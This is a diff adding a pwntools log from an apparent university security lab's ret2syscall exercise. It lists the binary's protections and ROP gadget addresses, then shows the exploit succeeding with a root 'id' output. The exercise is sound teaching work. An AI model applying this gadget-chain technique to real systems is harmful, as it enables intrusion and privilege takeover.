@@ -1,0 +1,19 @@
+[*] '/Users/joypan/Downloads/研究生/教务/软件与系统安全/实验二/lab2a/2A/build/ret2syscall'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      Canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+    Debuginfo:  Yes
+[*] sh            = 0x80e5068
+[*] pop eax; ret  = 0x80b0d8a
+[*] pop ebx; ret  = 0x8049022
+[*] int 0x80      = 0x804a3e2
+[x] Starting local process '/usr/local/bin/docker'
+[+] Starting local process '/usr/local/bin/docker': pid 84473
+Bye!
+PWNED_RET2SYSCALL
+uid=0(root) gid=0(root) groups=0(root)
+
+[*] Process '/usr/local/bin/docker' stopped with exit code 0 (pid 84473)
